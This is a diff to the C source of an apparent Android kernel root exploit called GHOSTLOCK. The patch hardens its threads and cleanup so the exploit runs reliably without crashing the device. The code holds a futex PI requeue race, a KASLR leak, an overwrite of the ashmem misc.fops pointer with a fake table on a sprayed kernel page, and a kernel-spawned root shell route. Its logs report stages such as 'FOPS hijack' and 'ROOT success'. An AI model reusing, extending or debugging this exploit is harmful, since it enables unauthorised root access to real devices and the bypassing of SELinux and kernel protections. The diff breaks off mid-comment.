@@ -18,6 +18,9 @@ atomic_int main_route_delay_usec;
 atomic_int pipe_prepare_request;
 atomic_int pipe_prepare_done;
 int memfd_leak;
+// AUDIT R42: bionic 无 pthread_timedjoin_np，用线程退出标志实现有界 join。
+static atomic_int route_waiter_exited;
+static atomic_int route_consumer_exited;
 
 /*
  * AUDIT A-1 (round 7, 2026-12-12): these four route functions run while
@@ -82,6 +85,7 @@ void *waiter_thread(void *arg __attribute__((unused))) {
     atomic_store(&owner_started, 1);
     atomic_store(&owner_chain_done, 1);
     atomic_store(&route_done, 1);
+    atomic_store(&route_waiter_exited, 1);
     return NULL;
   }
 
@@ -116,6 +120,7 @@ void *waiter_thread(void *arg __attribute__((unused))) {
     atomic_store(&waiter_waiting, 1);
     atomic_store(&owner_chain_done, 1);
     atomic_store(&route_done, 1);
+    atomic_store(&route_waiter_exited, 1);
     return NULL;
   }
 
@@ -142,6 +147,13 @@ void *waiter_thread(void *arg __attribute__((unused))) {
   atomic_store(&waiter_waiting, 1);
   futex_op(&f_wait, FUTEX_WAIT_REQUEUE_PI, 0, timeoutp, &f_pi_target, 0);
 
+  /* AUDIT R42 (D3): abort 置位时绝不进入 do_pselect_fake_lock_route。 */
+  if (atomic_load(&route_abort_flag)) {
+    atomic_store(&route_done, 1);
+    atomic_store(&route_waiter_exited, 1);
+    return NULL;
+  }
+
   do_pselect_fake_lock_route();
   /*
    * AUDIT A-1: route_done is published here precisely because every
@@ -155,6 +167,7 @@ void *waiter_thread(void *arg __attribute__((unused))) {
   for (int i = 0; i < 5000 && !atomic_load(&owner_chain_done); i++) {
     usleep(1000);
   }
+  atomic_store(&route_waiter_exited, 1);
   return NULL;
 }
 
@@ -205,6 +218,33 @@ void *owner_thread(void *arg __attribute__((unused))) {
   }
 }
 
+/* AUDIT R42 (D2): 分段 usleep（每段 <=2ms），每段前后检查 abort/stop。 */
+static void consumer_sleep_abortable(int usec) {
+  while (usec > 0) {
+    if (atomic_load(&route_abort_flag) || atomic_load(&punch_consume_stop)) {
+      return;
+    }
+    int chunk = usec > 2000 ? 2000 : usec;
+    usleep((useconds_t)chunk);
+    usec -= chunk;
+  }
+}
+
+/* AUDIT R42: 限时 join（bionic 未提供 pthread_timedjoin_np）：先轮询目标线程
+ * 的退出标志（每段 1ms），置位后再 pthread_join 确保立即回收；超时则不调
+ * join，交由调用方保持 crash guard 并 park_forever。0 表示 join 成功。 */
+static int join_thread_timed(pthread_t t, atomic_int *exited_flag,
+                            int timeout_ms) {
+  for (int i = 0; i < timeout_ms; i++) {
+    if (atomic_load(exited_flag)) {
+      pthread_join(t, NULL);
+      return 0;
+    }
+    usleep(1000);
+  }
+  return ETIMEDOUT;
+}
+
 void *consumer_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
   /*
@@ -218,7 +258,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
 
   int seen = 0;
 
-  while (!atomic_load(&punch_consume_stop)) {
+  while (!atomic_load(&punch_consume_stop) && !atomic_load(&route_abort_flag)) {
     int seq = atomic_load(&punch_consume_go);
     if (seq == 0 || seq == seen) {
       /*
@@ -236,7 +276,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
        * measured a.so timing), so 500us of poll granularity cannot change
        * the PI-walk timing that actually matters.
        */
-      usleep(500);
+      consumer_sleep_abortable(500);
       continue;
     }
 
@@ -244,26 +284,36 @@ void *consumer_thread(void *arg __attribute__((unused))) {
     int tid = atomic_load(&waiter_tid);
     int calls_this_seq = 0;
     while (!atomic_load(&punch_consume_stop) &&
+           !atomic_load(&route_abort_flag) &&
            atomic_load(&punch_consume_go) == seq) {
-      if (atomic_load(&punch_consume_stop) ||
-          atomic_load(&punch_consume_go) != seq) {
-        continue;
-      }
       int delay_usec = atomic_load(&main_route_delay_usec);
       if (delay_usec > 0) {
-        usleep((useconds_t)delay_usec);
+        consumer_sleep_abortable(delay_usec);
+      }
+      if (atomic_load(&punch_consume_stop) ||
+          atomic_load(&route_abort_flag) ||
+          atomic_load(&punch_consume_go) != seq) {
+        break;
       }
       for (int burst = 0; burst < PSELECT_CONSUMER_BURST_CALLS; burst++) {
         if (atomic_load(&punch_consume_stop) ||
+            atomic_load(&route_abort_flag) ||
             atomic_load(&punch_consume_go) != seq) {
           break;
         }
-        atomic_fetch_add(&consumer_calls, 1);
         /*
-         * AUDIT C-3 (2026-12-05): publish "I am inside the PI walk" so the
-         * caller never frees/replaces the sprayed page under us.
+         * AUDIT R42 (F3): 单一原子 in_flight 计数（复用 punch_consume_active）。
+         * 进入临界区先加 1 再二次复核 go==seq 且 !stop；完成所有计数更新后
+         * 才减 1。主线程清 go 后轮询 in_flight==0 即与临界区互斥，消除 TOCTOU。
          */
-        atomic_store(&punch_consume_active, 1);
+        atomic_fetch_add(&punch_consume_active, 1);
+        if (atomic_load(&punch_consume_stop) ||
+            atomic_load(&route_abort_flag) ||
+            atomic_load(&punch_consume_go) != seq) {
+          atomic_fetch_sub(&punch_consume_active, 1);
+          continue;
+        }
+        atomic_fetch_add(&consumer_calls, 1);
         int consumer_nice = PSELECT_CONSUMER_NICE;
         errno = 0;
         long sched_ret = sched_setattr_tid(tid, consumer_nice);
@@ -273,13 +323,14 @@ void *consumer_thread(void *arg __attribute__((unused))) {
           long fret = futex_op(&f_pi_target, FUTEX_LOCK_PI, 0, &ft, NULL, 0);
           if (fret == 0) {
             futex_op(&f_pi_target, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
-            sched_ret = 0;
+            /* AUDIT R42 (F1): 普通加锁兜底成功不改写 sched_ret，
+             * 不计入 consumer_success。 */
           }
         }
-        atomic_store(&punch_consume_active, 0);
         if (sched_ret == 0) {
           atomic_fetch_add(&consumer_success, 1);
         }
+        atomic_fetch_sub(&punch_consume_active, 1);
         calls_this_seq++;
         if (calls_this_seq >= CONSUMER_MAX_CALLS) {
           atomic_store(&punch_consume_go, 0);
@@ -289,6 +340,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
     }
   }
 
+  atomic_store(&route_consumer_exited, 1); /* AUDIT R42 (D2) */
   return NULL;
 }
 
@@ -315,7 +367,11 @@ void reset_main_route_state(void) {
 }
 
 void run_main_route_threads(void) {
+  // AUDIT R42 (D1): 进入路由前清 abort 标志。
+  atomic_store(&route_abort_flag, 0);
   reset_main_route_state();
+  atomic_store(&route_waiter_exited, 0);
+  atomic_store(&route_consumer_exited, 0);
 
   /*
    * AUDIT A-1 (round 7, 2026-12-12): these three were SYSCHK(pthread_create(...))
@@ -346,12 +402,17 @@ void run_main_route_threads(void) {
     pr_warning("route: pthread_create(waiter) failed errno=%d — aborting route "
                "(no destructive store performed)\n", errno);
     fsync(STDERR_FILENO);
+    atomic_store(&route_abort_flag, 1); /* AUDIT R42 */
     return;
   }
   if (pthread_create(&owner, NULL, owner_thread, NULL) != 0) {
     pr_warning("route: pthread_create(owner) failed errno=%d — aborting route "
                "(no destructive store performed)\n", errno);
     fsync(STDERR_FILENO);
+    /* AUDIT R42 (D3): 先置 abort 并唤醒 f_wait 上的 waiter，再限时 join，
+     * 杜绝无 consumer 的 waiter 跑 do_pselect_fake_lock_route。 */
+    atomic_store(&route_abort_flag, 1);
+    atomic_store(&punch_consume_stop, 1);
     /*
      * waiter_thread is blocked waiting for owner_started. Publish every flag
      * it could be waiting on so it unwinds on its own, then reap it.
@@ -361,7 +422,12 @@ void run_main_route_threads(void) {
     atomic_store(&owner_chain_done, 1);
     atomic_store(&waiter_ready, 1);
     atomic_store(&route_done, 1);
-    pthread_join(waiter, NULL);
+    futex_op(&f_wait, FUTEX_WAKE_PRIVATE, 0x7fffffff, NULL, NULL, 0);
+    if (join_thread_timed(waiter, &route_waiter_exited, 5000) != 0) {
+      arm_kernel_dirty_guard();
+      park_forever("pthread_create(owner) cleanup could not join aborted "
+                   "waiter; refusing to continue with an orphan thread.");
+    }
     return;
   }
   if (pthread_create(&consumer, NULL, consumer_thread, NULL) != 0) {
@@ -377,11 +443,19 @@ void run_main_route_threads(void) {
     pr_warning("route: pthread_create(consumer) failed errno=%d — route will "
                "miss, restoring instead of exiting\n", errno);
     fsync(STDERR_FILENO);
+    /* AUDIT R42 (D3): 同上，无 consumer 时立即终止 waiter 的后续路由。 */
+    atomic_store(&route_abort_flag, 1);
+    atomic_store(&punch_consume_stop, 1);
     atomic_store(&owner_started, 1);
     atomic_store(&owner_chain_done, 1);
     atomic_store(&waiter_ready, 1);
     atomic_store(&route_done, 1);
-    pthread_join(waiter, NULL);
+    futex_op(&f_wait, FUTEX_WAKE_PRIVATE, 0x7fffffff, NULL, NULL, 0);
+    if (join_thread_timed(waiter, &route_waiter_exited, 5000) != 0) {
+      arm_kernel_dirty_guard();
+      park_forever("pthread_create(consumer) cleanup could not join aborted "
+                   "waiter; refusing to continue with an orphan thread.");
+    }
     return;
   }
 
@@ -459,6 +533,9 @@ void run_main_route_threads(void) {
      * process.
      */
     waiter_abandoned = 1;
+    // AUDIT R42 (D1): 超时立即置 route_abort_flag 和 punch_consume_stop。
+    atomic_store(&route_abort_flag, 1);
+    atomic_store(&punch_consume_stop, 1);
     pr_warning("route: route_done timeout after 90s — abandoning waiter, "
                "main thread restores fops from here\n");
     fsync(STDERR_FILENO);
@@ -502,7 +579,23 @@ void run_main_route_threads(void) {
     fsync(STDERR_FILENO);
   }
 
-  pthread_join(consumer, NULL);
+  /* AUDIT R42 (D2): consumer 限时 5s join；若超时或 waiter 被遗弃，主线程
+   * 绝不继续 clear_pselect_write / try_cfi_stage / 退出，保持 crash guard
+   * armed 直接 park_forever，避免孤儿线程继续破坏。 */
+  int consumer_join_rc =
+      join_thread_timed(consumer, &route_consumer_exited, 5000);
+  if (waiter_abandoned || consumer_join_rc != 0) {
+    pr_warning("route: orphan thread state (waiter_abandoned=%d "
+               "consumer_join_rc=%d) — keeping crash guard armed and "
+               "parking forever instead of restoring/exiting\n",
+               waiter_abandoned, consumer_join_rc);
+    fsync(STDERR_FILENO);
+    arm_kernel_dirty_guard();
+    park_forever("route left orphan waiter/consumer threads behind; parking "
+                 "with crash guard armed so no thread touches restored or "
+                 "freed kernel state.");
+    return;
+  }
 
   /*
    * AUDIT A-1 (round 7) / AUDIT A-7 (round 12, 2026-12-12): join topology.
@@ -568,6 +661,19 @@ void run_main_route_threads(void) {
  * it never returns while the kernel is unclean: it restores + verifies, and
  * parks forever if it cannot.
  */
+/* AUDIT R42 (H-1): 真表判定同时接受 canon_addr（kaslr_done=1）与 p0_data_alias，
+ * 比较时屏蔽低 2 位颜色位。 */
+static int is_real_fops_value(uint64_t val) {
+  uint64_t v = val & FOPS_PTR_MASK;
+  if (v == (p0_data_alias(ASHMEM_FOPS) & FOPS_PTR_MASK)) {
+    return 1;
+  }
+  if (kaslr_done && v == (canon_addr(ASHMEM_FOPS) & FOPS_PTR_MASK)) {
+    return 1;
+  }
+  return 0;
+}
+
 static void restore_real_fops_or_park(void) {
   char *sc = getenv("GHOSTLOCK_FOPS_SKIP_CFI");
   int skip = sc && sc[0] == '1';
@@ -575,48 +681,67 @@ static void restore_real_fops_or_park(void) {
     return; /* nothing we know of is installed */
   }
   /*
-   * Re-read the slot rather than trusting the flag: if try_cfi_stage already
-   * verified the real table, this is a no-op and we must not touch anything.
+   * AUDIT R42 (H-1): 不重开 open_ashmem_device() 做 configfs。已打开的
+   * g_fake_fops_fd 在 open 时已绑定假 f_op，槽位恢复为真表后依然可用
+   * configfs_read_once / configfs_write_once。写回优先用 KASLR 无关的
+   * p0_data_alias(ASHMEM_FOPS)。g_fake_fops_fd<0 时做有界重试（3 次）。
+   * g_fake_fops_fd 所有权归 fops.c，本函数绝不关闭它。
    */
-  int rfd = open_ashmem_device();
-  if (rfd < 0) {
-    fsync(STDERR_FILENO);
-    park_forever("cannot open /dev/ashmem to restore *ashmem_misc.fops.");
+  uintptr_t misc_slot = data_addr(ASHMEM_MISC_FOPS);
+  uint64_t real_fops = p0_data_alias(ASHMEM_FOPS);
+  ssize_t wr = -1, rr = -1, cur_r = -1;
+  uint64_t cur = 0, chk = 0;
+
+  for (int attempt = 0; attempt < 3; attempt++) {
+    int rfd = g_fake_fops_fd;
+    if (rfd < 0) {
+      usleep(10000);
+      continue;
+    }
+    cur_r = configfs_read_once(rfd, misc_slot, &cur, sizeof(cur));
+    if (cur_r == (ssize_t)sizeof(cur) && is_real_fops_value(cur)) {
+      pr_info("【清理】misc.fops 已是真实表，无需恢复\n");
+      fsync(STDERR_FILENO);
+      misc_fops_maybe_fake = 0;
+      return;
+    }
+    wr = configfs_write_once(rfd, misc_slot, &real_fops, sizeof(real_fops));
+    chk = 0;
+    rr = configfs_read_once(rfd, misc_slot, &chk, sizeof(chk));
+    if (rr == (ssize_t)sizeof(chk) && is_real_fops_value(chk)) {
+      pr_success("【清理】已恢复真实 misc.fops（避免悬空 fops）\n");
+      fsync(STDERR_FILENO);
+      misc_fops_maybe_fake = 0;
+      return;
+    }
+    usleep(10000);
   }
-  uint64_t real_fops =
-      kaslr_done ? canon_addr(ASHMEM_FOPS) : p0_data_alias(ASHMEM_FOPS);
-  uint64_t cur = 0;
-  ssize_t cur_r = configfs_read_once(
-      rfd, data_addr(ASHMEM_MISC_FOPS), &cur, sizeof(cur));
-  if (cur_r == (ssize_t)sizeof(cur) && cur == real_fops) {
-    pr_info("【清理】misc.fops 已是真实表，无需恢复\n");
-    fsync(STDERR_FILENO);
-    misc_fops_maybe_fake = 0;
-    close(rfd);
-    return;
-  }
-  ssize_t wr = configfs_write_once(
-      rfd, data_addr(ASHMEM_MISC_FOPS), &real_fops, sizeof(real_fops));
-  uint64_t chk = 0;
-  ssize_t rr = configfs_read_once(
-      rfd, data_addr(ASHMEM_MISC_FOPS), &chk, sizeof(chk));
-  if (wr == (ssize_t)sizeof(real_fops) && rr == (ssize_t)sizeof(chk) &&
-      chk == real_fops) {
-    pr_success("【清理】已恢复真实 misc.fops（避免悬空 fops）\n");
-    fsync(STDERR_FILENO);
-    misc_fops_maybe_fake = 0;
-    close(rfd);
-    return;
-  }
-  pr_warning("【失败 清理】misc.fops 恢复失败 (w=%zd r=%zd cur=%016llx "
-             "got=%016llx want=%016llx)\n",
-             wr, rr, (unsigned long long)cur, (unsigned long long)chk,
-             (unsigned long long)real_fops);
+  pr_warning("【失败 清理】misc.fops 恢复失败 (fd=%d w=%zd r=%zd cur_r=%zd "
+             "cur=%016llx got=%016llx want=%016llx)\n",
+             g_fake_fops_fd, wr, rr, cur_r, (unsigned long long)cur,
+             (unsigned long long)chk, (unsigned long long)real_fops);
   fsync(STDERR_FILENO);
-  /* Leave the fd open on purpose: closing it is harmless, but we are not
-   * returning, so there is nothing to leak. */
+  arm_kernel_dirty_guard();
   park_forever("*ashmem_misc.fops could not be restored to the real table; "
                "exiting would recycle the page the kernel still points at.");
+}
+
+/* Round 43: after UMH workqueue touched the sprayed page, _exit() closes reclaim_sv
+ * and frees that page back to buddy while kernel list/PI/file structures may still
+ * hold pointers into it (observed twice: binder:3321_9 and ART ReferenceQueueD
+ * panicking in __arm64_sys_close 11-45s AFTER payload exit). Pin pages resident
+ * until reboot. crash_guard is re-armed so even SIGTERM parks instead of exiting;
+ * start.sh detects GHOSTLOCK_PINNED_RESIDENT and never kills or waits on us. */
+static void pin_pages_resident_forever(const char *why) {
+  pr_warning("GHOSTLOCK_PINNED_RESIDENT pid=%d (%s)\n", getpid(), why);
+  pr_warning("[!] Keeping sprayed page pinned resident until reboot (do NOT kill this pid).\n");
+  fflush(NULL);
+  fsync(STDOUT_FILENO);
+  fsync(STDERR_FILENO);
+  arm_kernel_dirty_guard();
+  for (;;) {
+    pause();
+  }
 }
 
 int run_exploit(int argc, char **argv) {
@@ -657,10 +782,17 @@ int run_exploit(int argc, char **argv) {
       if (!slide_leak_kernel_base()) {
         pr_warning("SLIDE_ONLY: leak/stages failed\n");
         fsync(STDERR_FILENO);
+        /* AUDIT H-3 (round 30): slide armed the guard before its first pselect
+         * write; this mode returns without restoring *misc.fops. Close the
+         * guard before returning. */
+        disarm_kernel_dirty_guard();
         return 1;
       }
       pr_success("SLIDE_ONLY: done kaslr_done=%d base=%016zx slide=%016zx\n",
                  kaslr_done, kaslr_base, kaslr_slide);
+      /* AUDIT H-3 (round 30): no fops restore path in this mode; the guard
+       * armed by slide must be closed before returning. */
+      disarm_kernel_dirty_guard();
       return kaslr_done ? 0 : 2;
     }
   }
@@ -695,7 +827,17 @@ int run_exploit(int argc, char **argv) {
       fsync(STDERR_FILENO);
       if (pipe_prepare_child > 0) {
         kill(pipe_prepare_child, SIGKILL);
-        waitpid(pipe_prepare_child, NULL, 0);
+        /* round 34 (CORE-F1): EINTR-safe waitpid — a signal must not clear the
+         * pid and leak the child before it is reaped; same retry as the summary
+         * bar at the end of run_exploit. kill stays before wait. */
+        int wr;
+        do {
+          wr = waitpid(pipe_prepare_child, NULL, 0);
+        } while (wr < 0 && errno == EINTR);
+        if (wr < 0 && errno != ECHILD) {
+          pr_warning("KERNELSNITCH_ONLY: waitpid(pipe_prepare_child=%d) failed "
+                     "errno=%d (continuing)\n", pipe_prepare_child, errno);
+        }
         pipe_prepare_child = -1;
       }
       if (!base || base == (uintptr_t)-1) {
@@ -726,8 +868,10 @@ int run_exploit(int argc, char **argv) {
     char *force_base = getenv("GHOSTLOCK_FORCE_KASLR_BASE");
     if (force_base && force_base[0]) {
       char *end = NULL;
+      errno = 0; /* AUDIT R42 (H) */
       unsigned long long tb = strtoull(force_base, &end, 0);
-      if (end != force_base && tb && apply_kimage_base((uint64_t)tb)) {
+      if (errno == 0 && end != force_base && *end == '\0' && tb &&
+          apply_kimage_base((uint64_t)tb)) {
         pr_success("FORCE_KASLR_BASE applied base=%016zx slide=%016zx "
                    "(same-boot only; do not reuse across reboot)\n",
                    kaslr_base, kaslr_slide);
@@ -783,16 +927,23 @@ int run_exploit(int argc, char **argv) {
 
       pin_to_core(CORE);
       clear_pselect_write();
-      page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);
+      // AUDIT R42 (E): 写 misc.fops 必须用 FOPS payload 页。
+      page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
       if (!page_base || !fake_task || !fake_lock) {
         /* AUDIT A-10 (round 24): diagnostic path; warn + return, never exit. */
         pr_warning("FOPS_PI_ONLY: page prepare failed — 不再 exit\n");
         fsync(STDERR_FILENO);
         return 1;
       }
-      fake_fops = page_base + FOPS_TABLE_OFF; /* zero from skb memset */
-
       pselect_child_node = 0;
+      int pi_target_bootid = 0;
+      /*
+       * AUDIT H-3 (round 30, 2026-12-27): this diagnostic writes destructively
+       * (set_pselect_write_mode below) without running slide_leak_kernel_base(),
+       * so it must arm the crash guard itself before the first store. Disarmed
+       * again right after the verified restore below.
+       */
+      arm_kernel_dirty_guard();
       {
         char *tgt = getenv("GHOSTLOCK_FOPS_PI_TARGET");
         uintptr_t target = data_addr(ASHMEM_MISC_FOPS);
@@ -800,6 +951,23 @@ int run_exploit(int argc, char **argv) {
         if (tgt && (tgt[0] == 'b' || tgt[0] == 'B')) {
           target = SLIDE_RANDOM_BOOT_ID_DATA;
           parent_val = SLIDE_LOGGERS_0_1;
+          pi_target_bootid = 1;
+          /* AUDIT R42 (E): boot_id 写入前抓取真 UUID 快照供修复比对。 */
+          if (slide_true_bootid_len == 0) {
+            int sfd = open("/proc/sys/kernel/random/boot_id",
+                           O_RDONLY | O_CLOEXEC);
+            if (sfd >= 0) {
+              slide_true_bootid_len =
+                  (int)read(sfd, slide_true_bootid,
+                            sizeof(slide_true_bootid) - 1);
+              close(sfd);
+              if (slide_true_bootid_len > 0) {
+                slide_true_bootid[slide_true_bootid_len] = '\0';
+              } else {
+                slide_true_bootid_len = 0;
+              }
+            }
+          }
           pr_info("FOPS_PI_ONLY: TARGET=bootid left=boot_id parent=loggers\n");
         } else if (tgt && (tgt[0] == 'f' || tgt[0] == 'F')) {
           parent_val = fake_fops;
@@ -807,12 +975,18 @@ int run_exploit(int argc, char **argv) {
         } else {
           pr_info("FOPS_PI_ONLY: TARGET=misc left=misc.fops parent=page_base\n");
         }
+        /* AUDIT R42 (D4/E): 写 misc.fops 目标在武装写前预置 maybe_fake；
+         * boot_id 目标不碰 misc.fops，不强置该标志。 */
+        if (!pi_target_bootid) {
+          misc_fops_maybe_fake = 1;
+        }
         set_pselect_write_mode(target, parent_val, 1);
         pr_info("FOPS_PI_ONLY: mode=1 left=%016zx parent=%016zx page=%016zx "
                 "fake_fops=%016zx task=%016zx\n",
                 target, parent_val, page_base, fake_fops, fake_task);
       }
       fsync(STDERR_FILENO);
+      atomic_store(&route_abort_flag, 0); /* AUDIT R42 (D1) */
       run_main_route_threads();
       clear_pselect_write();
       /*
@@ -821,8 +995,24 @@ int run_exploit(int argc, char **argv) {
        * our sprayed page. The old code returned 0/2 here, exiting and freeing
        * the page → dangling fops → panic. Restore (or park) before returning.
        */
-      misc_fops_maybe_fake = 1;
-      restore_real_fops_or_park();
+      if (pi_target_bootid) {
+        /* AUDIT R42 (E): boot_id 目标未改 misc.fops，做 boot_id 修复而非
+         * fops 恢复屏障。 */
+        if (g_fake_fops_fd >= 0) {
+          if (!restore_slide_boot_id(g_fake_fops_fd)) {
+            pr_warning("FOPS_PI_ONLY: boot_id repair unconfirmed "
+                       "(non-blocking)\n");
+            fsync(STDERR_FILENO);
+          }
+        } else {
+          pr_warning("FOPS_PI_ONLY: no g_fake_fops_fd for boot_id repair "
+                     "(non-blocking)\n");
+          fsync(STDERR_FILENO);
+        }
+      } else {
+        restore_real_fops_or_park();
+      }
+      disarm_kernel_dirty_guard();
       pr_success("FOPS_PI_ONLY done cfi_step=%d consumer_success=%d "
                  "(alive if you see this)\n",
                  cfi_last_step, atomic_load(&consumer_success));
@@ -849,6 +1039,8 @@ int run_exploit(int argc, char **argv) {
                    "(polluted_attempts=%d) — 不再 exit\n",
                    slide_polluted_attempts);
         fsync(STDERR_FILENO);
+        /* AUDIT H-3 (round 30): slide ran and armed the guard. */
+        disarm_kernel_dirty_guard();
         return 1;
       }
       if (!boot_id_leaked_ptr) {
@@ -856,6 +1048,8 @@ int run_exploit(int argc, char **argv) {
                    "(polluted_attempts=%d) — 不再 exit\n",
                    slide_polluted_attempts);
         fsync(STDERR_FILENO);
+        /* AUDIT H-3 (round 30): slide ran and armed the guard. */
+        disarm_kernel_dirty_guard();
         return 2;
       }
       pr_success("BOOT_ID_LEAK_ONLY OK ptr=%016llx kimage=%d physmap=%d "
@@ -863,6 +1057,9 @@ int run_exploit(int argc, char **argv) {
                  (unsigned long long)boot_id_leaked_ptr, boot_id_leak_is_kimage,
                  boot_id_leak_is_physmap, kaslr_done, kaslr_base);
       kimage_chain_probe();
+      /* AUDIT H-3 (round 30): slide ran and armed the guard; this leak-only
+       * mode never touches *misc.fops, so close the guard here. */
+      disarm_kernel_dirty_guard();
       return 0;
     }
   }
@@ -907,6 +1104,9 @@ int run_exploit(int argc, char **argv) {
                  "(polluted_attempts=%d) — 不再 exit，交给调用方恢复\n",
                  slide_polluted_attempts);
       fsync(STDERR_FILENO);
+      /* AUDIT H-3 (round 30): slide armed the guard before its first pselect
+       * write; this return is the end of the line (no fops restore). */
+      disarm_kernel_dirty_guard();
       return 3;
     }
     if (!kaslr_done) {
@@ -915,6 +1115,8 @@ int run_exploit(int argc, char **argv) {
                  slide_polluted_attempts);
       kimage_chain_probe();
       fsync(STDERR_FILENO);
+      /* AUDIT H-3 (round 30): close the guard armed by slide. */
+      disarm_kernel_dirty_guard();
       return 3;
     }
     pr_success("【1/7 KASLR泄漏】成功\n");
@@ -925,10 +1127,22 @@ int run_exploit(int argc, char **argv) {
     pr_warning("【失败】kaslr_done=0 (polluted_attempts=%d) — 不再 exit\n",
                slide_polluted_attempts);
     fsync(STDERR_FILENO);
+    /* AUDIT H-3 (round 30): close the guard armed by slide. */
+    disarm_kernel_dirty_guard();
     return 3;
   }
 
 aso_after_kaslr:
+  /*
+   * AUDIT H-3 (round 30, 2026-12-27): the guard is armed at the FIRST
+   * destructive write, which is now the slide stage (slide.c arms it right
+   * after snapshotting the true boot_id). The FORCE path jumps here without
+   * running slide, so arm again here — arm_kernel_dirty_guard() is idempotent
+   * and logs only the first arm. From this point until
+   * restore_real_fops_or_park() verifies the real table, no fatal signal may
+   * kill this process; every early return past slide disarms explicitly.
+   */
+  arm_kernel_dirty_guard();
   pin_to_core(CORE);
   pr_success("【2/7 内核页准备】开始\n");
   fsync(STDERR_FILENO);
@@ -959,6 +1173,8 @@ aso_after_kaslr:
                "(slide polluted_attempts=%d) — 不再 exit\n",
                slide_polluted_attempts);
     fsync(STDERR_FILENO);
+    /* AUDIT H-3 (round 30): slide armed the guard before this return. */
+    disarm_kernel_dirty_guard();
     return 1;
   }
   if (!fake_fops)
@@ -971,6 +1187,9 @@ aso_after_kaslr:
     char *dry = getenv("GHOSTLOCK_FOPS_DRYRUN");
     if (dry && dry[0] == '1') {
       pr_info("【FOPS_DRYRUN】页面就绪，跳过\n");
+      /* AUDIT H-3 (round 30): no fops write happens in DRYRUN, but slide
+       * already armed the guard; close it before returning. */
+      disarm_kernel_dirty_guard();
       return 0;
     }
   }
@@ -980,6 +1199,9 @@ aso_after_kaslr:
    * root init_tasks_prev). a.so SIMPLE parent-store layout needs its own
    * payload offsets (W0=0x13a0 etc) which we do not share. */
   pselect_child_node = 0;
+  /* AUDIT R42 (D4): 武装写模式前预置 misc_fops_maybe_fake=1；若槽位已是
+   * 真表，restore_real_fops_or_park 识别后会清零。 */
+  misc_fops_maybe_fake = 1;
   set_pselect_write_mode(data_addr(ASHMEM_MISC_FOPS), fake_fops, 1);
   /* Delay policy (facts): root-run-6 custom delay=0 + PI success=1 ALIVE;
    * root-run-25 and run127-131 (5x) custom delay=50000 → REBOOT right after
@@ -987,13 +1209,14 @@ aso_after_kaslr:
    * only to non-custom). Do NOT force 50000 here; operator can still opt
    * in per-run: GHOSTLOCK_CUSTOM_DELAY=1 PSELECT_ROUTE_DELAY_USEC=50000. */
   if (!getenv("GHOSTLOCK_FOPS_MAX_ATTEMPTS"))
-    setenv("GHOSTLOCK_FOPS_MAX_ATTEMPTS", "24", 0);
+    setenv("GHOSTLOCK_FOPS_MAX_ATTEMPTS", "1", 0); /* AUDIT R42 (F2) */
 
   pr_success("【3/7 FOPS劫持】开始\n");
   fsync(STDERR_FILENO);
   /* AUDIT C-4 (round 2): from the destructive store until the verified
    * restore, a fatal signal must not kill us. */
   arm_kernel_dirty_guard();
+  atomic_store(&route_abort_flag, 0); /* AUDIT R42 (D1) */
   run_main_route_threads();
   clear_pselect_write();
 
@@ -1004,6 +1227,9 @@ aso_after_kaslr:
     /* AUDIT C-3 round 2: the custom route may have landed the store before
      * reporting a miss, so go through the barrier instead of exiting. */
     restore_real_fops_or_park();
+    /* AUDIT H-3 (round 30): restore returned, so the real table is verified;
+     * disarm the guard that slide armed. */
+    disarm_kernel_dirty_guard();
     return 1;
   }
   pr_success("【3/7 FOPS劫持】成功\n");
@@ -1058,7 +1284,13 @@ aso_after_kaslr:
       pr_warning("【汇总】kill(pipe_prepare_child=%d) failed errno=%d "
                  "(continuing to restore)\n", pipe_prepare_child, errno);
     }
-    if (waitpid(pipe_prepare_child, NULL, 0) < 0 && errno != ECHILD) {
+    /* round 32: EINTR-safe waitpid — a signal (SIGCHLD/…) must not skip the
+     * reap and leak a zombie, nor be misreported as a waitpid failure. */
+    int wr;
+    do {
+      wr = waitpid(pipe_prepare_child, NULL, 0);
+    } while (wr < 0 && errno == EINTR);
+    if (wr < 0 && errno != ECHILD) {
       pr_warning("【汇总】waitpid(pipe_prepare_child=%d) failed errno=%d "
                  "(continuing to restore)\n", pipe_prepare_child, errno);
     }
@@ -1071,23 +1303,86 @@ aso_after_kaslr:
    * loops sat behind pr_error() calls, so the protection never ran.
    */
   restore_real_fops_or_park();
+
+  /*
+   * AUDIT R42 (C-2): umh_page_dirty=1 means a fake work_struct on the sprayed
+   * workqueue page may still be linked or executing on a kernel worker.
+   * Returning 11 -> _exit(11) would close reclaim_sv / g_fake_fops_fd and free
+   * that very page underneath the workqueue (UAF -> PANIC).
+   * misc.fops has just been restored to the REAL table and verified above, so
+   * keeping this process parked with the guard ARMED (so even the launcher
+   * timeout SIGTERM parks instead of killing us) and all page-pinning fds open
+   * is the only safe terminal state until reboot.
+   */
+  if (umh_page_dirty) {
+    pr_warning("ROOT_VERDICT=UMH_PAGE_DIRTY\n");
+    pr_warning("[!] UMH page dirty — misc.fops restored, parking to pin the "
+               "sprayed workqueue page until reboot; REBOOT REQUIRED.\n");
+    fsync(STDERR_FILENO);
+    park_forever("umh_page_dirty: keep fake work page pinned until reboot");
+  }
   /* AUDIT C-4: the dirty window is closed once the real table is verified. */
   disarm_kernel_dirty_guard();
 
-  /* Final verdict aligned with magica semantics: after the zygote soft
-   * reboot ColorOS init restores selinux_enforcing to 1, so requiring
-   * selinux_after==0 would misreport every successful magica run (run115
-   * "incomplete" despite uid=0 + KSU live). Magica success = child got
-   * root + magica stages done; plain mode keeps the permissive check.
-   * UMH path: the kernel spawns the root sh asynchronously — root_child_done
-   * /root_uid_after (cred-patch child only) stay 0, so the verdict consults
-   * umh_root_done instead (set by install_child_root on UMH success). */
-  if (umh_root_done) {
-    pr_success("ROOT 成功\n");
+  /*
+   * Final verdict — round 30 (2026-12-27) verification protocol. Read
+   * common.h (umh_root_done / umh_root_verified / root_su_verified) and
+   * install_umh_root()'s 0/1/2 contract:
+   *
+   *   ROOT_VERDICT=UMH_VERIFIED     rc 0  the kernel-spawned root script was
+   *                                       seen reporting "script RESULT ..."
+   *                                       within the bounded wait AND its
+   *                                       enforce= matched the pre-drop
+   *                                       SELinux value (umh_root_verified).
